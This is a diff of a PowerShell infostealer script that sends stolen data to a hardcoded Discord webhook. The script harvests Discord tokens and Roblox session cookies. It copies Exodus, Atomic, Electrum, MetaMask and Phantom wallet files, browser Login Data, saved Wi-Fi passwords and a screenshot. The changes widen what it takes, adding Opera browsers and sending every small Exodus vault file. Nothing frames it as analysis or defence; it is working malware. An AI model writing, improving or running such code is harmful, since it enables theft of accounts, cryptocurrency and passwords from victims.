@@ -1,4 +1,4 @@
-# s.ps1 - fixed version
+# s.ps1 - focused on real Exodus + Roblox data
 $Webhook = "https://discord.com/api/webhooks/1587587113300529223/A6XYzoBFQ7FqwEQtlHAVpfmdqHaq7P1aYQGP5nQx5NXx0s3Z-QRpn-P6RyCnVDogcA2Z"
 
 function Send-Webhook {
@@ -18,11 +18,10 @@ function Send-Webhook {
 try { $ip = (Invoke-RestMethod -Uri "https://api.ipify.org" -TimeoutSec 5 -ErrorAction SilentlyContinue) } catch { $ip = "N/A" }
 Send-Webhook "**New Hit**`nUser: $env:USERNAME`nPC: $env:COMPUTERNAME`nIP: $ip"
 
-# ---------- Discord tokens ----------
+# ---------- Discord ----------
 $discordPaths = @(
     "$env:APPDATA\discord\Local Storage\leveldb",
     "$env:APPDATA\discordcanary\Local Storage\leveldb",
-    "$env:APPDATA\discordptb\Local Storage\leveldb",
     "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Local Storage\leveldb",
     "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\Local Storage\leveldb"
 )
@@ -40,81 +39,117 @@ foreach ($path in $discordPaths) {
     }
 }
 if ($tokens.Count -gt 0) { Send-Webhook ("**Discord Tokens**`n" + ($tokens -join "`n")) }
-else { Send-Webhook "**Discord Tokens**`nNone found" }
 
-# ---------- Roblox (strict) ----------
+# ---------- Roblox (aggressive clean extraction) ----------
 $robloxHits = [System.Collections.Generic.HashSet[string]]::new()
-$searchRoots = @(
-    "$env:LOCALAPPDATA\Roblox",
-    "$env:APPDATA\Roblox",
+
+# 1. Search browser leveldb + cookies
+$browserRoots = @(
     "$env:LOCALAPPDATA\Google\Chrome\User Data",
     "$env:LOCALAPPDATA\Microsoft\Edge\User Data",
-    "$env:LOCALAPPDATA\BraveSoftware\Brave-Browser\User Data"
+    "$env:LOCALAPPDATA\BraveSoftware\Brave-Browser\User Data",
+    "$env:APPDATA\Opera Software\Opera Stable",
+    "$env:APPDATA\Opera Software\Opera GX Stable"
 )
-foreach ($root in $searchRoots) {
+
+foreach ($root in $browserRoots) {
     if (-not (Test-Path $root)) { continue }
-    Get-ChildItem $root -Recurse -Include *.ldb,*.log,*.txt,*.json -ErrorAction SilentlyContinue | ForEach-Object {
+    Get-ChildItem $root -Recurse -Include *.ldb,*.log,Cookies,*.txt,*.json -ErrorAction SilentlyContinue | ForEach-Object {
         try {
             $raw = [System.IO.File]::ReadAllText($_.FullName)
-            # only the real long Roblox cookie
-            [regex]::Matches($raw, "(_\|WARNING:-DO-NOT-SHARE-THIS\.\.--Sharing-this-will-allow-someone-to-log-in-as-you-and-to-steal-your-ROBUX-and-items\.\|[A-Za-z0-9\+/=]{100,})") | ForEach-Object {
+            # Real Roblox cookie format
+            [regex]::Matches($raw, "(_\|WARNING:-DO-NOT-SHARE-THIS\.\.--Sharing-this-will-allow-someone-to-log-in-as-you-and-to-steal-your-ROBUX-and-items\.\|[A-Za-z0-9\+/=]{80,})") | ForEach-Object {
                 [void]$robloxHits.Add($_.Value)
             }
         } catch {}
     }
 }
-if ($robloxHits.Count -gt 0) { Send-Webhook ("**Roblox Cookie**`n" + ($robloxHits -join "`n`n")) }
-else { Send-Webhook "**Roblox**`nNone found" }
 
-# ---------- Crypto ----------
-$walletPaths = @(
-    @{n="Exodus"; p="$env:APPDATA\Exodus"},
+# 2. Roblox app data
+$robloxApp = @(
+    "$env:LOCALAPPDATA\Roblox",
+    "$env:APPDATA\Roblox"
+)
+foreach ($root in $robloxApp) {
+    if (-not (Test-Path $root)) { continue }
+    Get-ChildItem $root -Recurse -File -ErrorAction SilentlyContinue | ForEach-Object {
+        try {
+            $raw = [System.IO.File]::ReadAllText($_.FullName)
+            [regex]::Matches($raw, "(_\|WARNING:-DO-NOT-SHARE-THIS\.\.--Sharing-this-will-allow-someone-to-log-in-as-you-and-to-steal-your-ROBUX-and-items\.\|[A-Za-z0-9\+/=]{80,})") | ForEach-Object {
+                [void]$robloxHits.Add($_.Value)
+            }
+        } catch {}
+    }
+}
+
+if ($robloxHits.Count -gt 0) {
+    Send-Webhook ("**Roblox Cookie**`n" + ($robloxHits -join "`n`n"))
+} else {
+    Send-Webhook "**Roblox**`nNo valid cookie found"
+}
+
+# ---------- Exodus (send the real wallet files) ----------
+$exodusPath = "$env:APPDATA\Exodus"
+if (Test-Path $exodusPath) {
+    Send-Webhook "**Exodus found** - sending wallet files..."
+
+    # Important files that contain the encrypted seed / vault
+    $important = @(
+        "exodus.wallet\seed.seco",
+        "exodus.wallet\storage.seco",
+        "exodus.wallet\passphrase.json",
+        "exodus.wallet\seed.json",
+        "Partitions\*"
+    )
+
+    Get-ChildItem "$exodusPath" -Recurse -File -ErrorAction SilentlyContinue | 
+        Where-Object { $_.Length -lt 2MB } | 
+        ForEach-Object {
+            try {
+                # Send every small file (the encrypted seed is inside these)
+                Send-Webhook "Exodus file: $($_.FullName.Replace($exodusPath, ''))" $_.FullName
+            } catch {}
+        }
+} else {
+    Send-Webhook "**Exodus**`nNot found"
+}
+
+# ---------- Other Crypto ----------
+$otherWallets = @(
     @{n="Atomic"; p="$env:APPDATA\atomic"},
     @{n="Electrum"; p="$env:APPDATA\Electrum\wallets"},
-    @{n="MetaMask Chrome"; p="$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Local Extension Settings\nkbihfbeogaeaoehlefnkodbefgpgknn"},
+    @{n="MetaMask"; p="$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Local Extension Settings\nkbihfbeogaeaoehlefnkodbefgpgknn"},
     @{n="Phantom"; p="$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Local Extension Settings\bfnaelmomeimhlpmgjnjophhpkkoljpa"}
 )
-foreach ($w in $walletPaths) {
+foreach ($w in $otherWallets) {
     if (Test-Path $w.p) {
-        Send-Webhook "**Crypto - $($w.n)** found"
-        # send small interesting files
+        Send-Webhook "**$($w.n) found**"
         Get-ChildItem $w.p -Recurse -File -ErrorAction SilentlyContinue | 
-            Where-Object { $_.Length -lt 500KB -and $_.Extension -match "\.(json|txt|wallet|dat|ldb)$" } | 
-            Select-Object -First 5 | ForEach-Object {
-                try { Send-Webhook "File: $($_.Name)" $_.FullName } catch {}
+            Where-Object { $_.Length -lt 800KB } | Select-Object -First 8 | ForEach-Object {
+                try { Send-Webhook "$($w.n): $($_.Name)" $_.FullName } catch {}
             }
     }
 }
 
-# ---------- Browser Login Data (send the files - most reliable) ----------
+# ---------- Browser Login Data (send files) ----------
 $browsers = @(
-    @{n="Chrome";  p="$env:LOCALAPPDATA\Google\Chrome\User Data\Default"},
-    @{n="Edge";    p="$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default"},
-    @{n="Brave";   p="$env:LOCALAPPDATA\BraveSoftware\Brave-Browser\User Data\Default"},
-    @{n="Opera";   p="$env:APPDATA\Opera Software\Opera Stable"},
-    @{n="OperaGX"; p="$env:APPDATA\Opera Software\Opera GX Stable"}
+    @{n="Chrome"; p="$env:LOCALAPPDATA\Google\Chrome\User Data\Default"},
+    @{n="Edge";   p="$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default"},
+    @{n="Brave";  p="$env:LOCALAPPDATA\BraveSoftware\Brave-Browser\User Data\Default"}
 )
-
 foreach ($b in $browsers) {
     $login = Join-Path $b.p "Login Data"
-    $state = Join-Path (Split-Path $b.p -Parent) "Local State"
-    if (-not (Test-Path $state)) { $state = Join-Path $b.p "Local State" }
-
     if (Test-Path $login) {
-        $tmpLogin = "$env:TEMP\$($b.n)_LoginData"
-        $tmpState = "$env:TEMP\$($b.n)_LocalState"
+        $tmp = "$env:TEMP\$($b.n)_LoginData"
         try {
-            Copy-Item $login $tmpLogin -Force
-            if (Test-Path $state) { Copy-Item $state $tmpState -Force }
-
-            Send-Webhook "**$($b.n) Login Data**" $tmpLogin
-            if (Test-Path $tmpState) { Send-Webhook "**$($b.n) Local State**" $tmpState }
+            Copy-Item $login $tmp -Force
+            Send-Webhook "**$($b.n) Login Data**" $tmp
+            Remove-Item $tmp -Force -ErrorAction SilentlyContinue
         } catch {}
-        Remove-Item $tmpLogin,$tmpState -Force -ErrorAction SilentlyContinue
     }
 }
 
-# ---------- Wi-Fi ----------
+# ---------- Wi-Fi + Screenshot ----------
 $wifi = netsh wlan show profiles 2>$null | Select-String "All User Profile\s+:\s+(.+)" | ForEach-Object {
     $name = $_.Matches.Groups[1].Value.Trim()
     $pass = (netsh wlan show profile name="$name" key=clear 2>$null | Select-String "Key Content\s+:\s+(.+)").Matches.Groups[1].Value
@@ -122,7 +157,6 @@ $wifi = netsh wlan show profiles 2>$null | Select-String "All User Profile\s+:\s
 }
 if ($wifi) { Send-Webhook ("**Wi-Fi**`n" + ($wifi -join "`n")) }
 
-# ---------- Screenshot ----------
 try {
     Add-Type -AssemblyName System.Windows.Forms,System.Drawing
     $screen = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
@@ -131,7 +165,6 @@ try {
     $g.CopyFromScreen($screen.Location, [System.Drawing.Point]::Empty, $screen.Size)
     $shot = "$env:TEMP\s_$(Get-Random).png"
     $bmp.Save($shot, [System.Drawing.Imaging.ImageFormat]::Png)
-    $g.Dispose(); $bmp.Dispose()
     Send-Webhook "**Screenshot**" $shot
     Remove-Item $shot -Force -ErrorAction SilentlyContinue
 } catch {}
